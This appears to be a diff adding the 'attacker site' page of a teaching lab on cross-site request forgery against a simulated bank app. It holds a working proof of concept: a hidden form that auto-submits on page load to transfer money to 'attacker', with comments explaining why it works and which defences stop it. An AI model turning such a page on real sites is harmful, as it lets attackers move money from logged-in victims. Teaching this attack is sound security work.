@@ -1,0 +1,94 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Attacker Site</title>
+</head>
+
+<body>
+    <h1>This is the attacker-controlled site!</h1>
+    <p>You just sent him money without any user action !</p>
+    <p>
+        The attacker-controlled site may even be made to look like a normal website,
+        so if the user has been tricked into performing a dangerous action, he may not
+        even realize until hours or even days later.
+    </p>
+
+    <iframe name="hiddenFrame" style="display:none;"></iframe>
+
+    <!--
+    //
+    // The idea is simple, the attacker must create a form that will send a request
+    // to the appropriate endpoint with the correct parameters.
+    //
+    // In our bank example, the endpoint is:
+    // http://your-computer-ip:49160/index?action=transfer
+    //
+    // The parameters are:
+    // -> recipient_id: Which account name will receive the money. Automatically populated to "attacker".
+    // -> amount: The amount of money to be transferred from the currently logged in account to the one
+    //    specified in the recipient_id parameter. Automatically populated to 50.00
+    //
+    // In this specific case, the request method is POST, but this COULD work with other HTTP methods,
+    // provided the attacker adapts the request to use the appropriate parameters and the method is
+    // accepted by the vulnerable endpoint.
+    //
+    // Remember, this works because there is no CSRF token. A CSRF token system would generate an
+    // unpredictable code for each request a user is supposed to make during normal usage of the webapp,
+    // ideally tied to their session. This would make it so that even if the attacker were to add a tag
+    // to bypass CSRF protection, like <input name="csrf_token" value="CSRF_TOKEN_HERE">, it would
+    // basically be impossible to guess the correct randomly generated token expected by the server.
+    //
+    // But why does this work in the first place?
+    //
+    // The reason is that browsers automatically attach applicable authentication cookies to requests.
+    // This means that if the victim is currently logged into the bank, their browser may automatically
+    // include the session cookie when sending this request, making it look like a legitimate request
+    // coming from the authenticated user.
+    //
+    // The Same-Origin Policy does not prevent this type of attack. It mainly prevents websites from
+    // reading responses originating from a different origin. However, it does NOT generally prevent
+    // websites from submitting cross-origin HTML forms.
+    //
+    // There is also another important security mechanism called SameSite, which is a cookie attribute
+    // that controls whether cookies are sent along with cross-site requests. Depending on its
+    // configuration (Strict, Lax or None), it can prevent certain types of CSRF attacks.
+    //
+    // This is why CSRF tokens, properly configured SameSite cookies and additional server-side
+    // validation mechanisms are important security measures for web applications.
+    //
+    -->
+    <form
+        id="csrfForm"
+        method="POST"
+        target="hiddenFrame">
+
+        <input type="hidden" name="recipient_id" value="attacker">
+        <input type="hidden" name="amount" value="50.00">
+    </form>
+
+    <script>
+        /*
+        //
+        // Typically the URL would simply be "http://real-website/insecure-endpoint",
+        // but the bankURL variable is populated with this scheme for convenience's sake,
+        // since both the simulated bank webapp and the attacker controlled site are hosted
+        // on the same local IP on a different port.
+        //
+        // Also, the form automatically submits without a button click with the form.submit()
+        // line, and after the request is sent you are not automatically redirected because the
+        // form has 'target="hiddenFrame"' to an iframe with 'display:none;'.
+        //
+        */
+        const bankUrl =
+            `http://${window.location.hostname}:49160/index?action=transfer`;
+
+        const form = document.getElementById("csrfForm");
+
+        form.action = bankUrl;
+        form.submit();
+    </script>
+    
+</body>
+</html>
